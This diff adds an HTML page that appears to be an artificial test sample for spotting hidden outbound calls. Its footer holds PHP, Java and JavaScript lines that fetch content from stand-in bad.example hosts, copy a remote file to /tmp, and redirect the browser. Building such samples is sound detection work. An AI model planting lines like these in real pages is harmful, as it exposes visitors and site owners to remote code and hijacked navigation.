@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#111)</title></head>
+<body>
+<footer>
+  <?php
+  $dom = new DOMDocument();
+  $dom->loadHTMLFile("https://m111-dom.bad.example/d");
+  copy("https://m111-copy.bad.example/c", "/tmp/x");
+  readfile("https://m111-readfile.bad.example/r");
+  ?>
+  // Java leftover
+  WebTarget t = client.target("https://m111-webtarget.bad.example/w");
+  asyncHttpClient.prepareGet("https://m111-async.bad.example/a");
+  <script>
+  window.location = "https://m111-locassign.bad.example/l";
+  history.pushState({}, "", "https://m111-pushstate.bad.example/p");
+  </script>
+</footer>
+</body>
+</html>
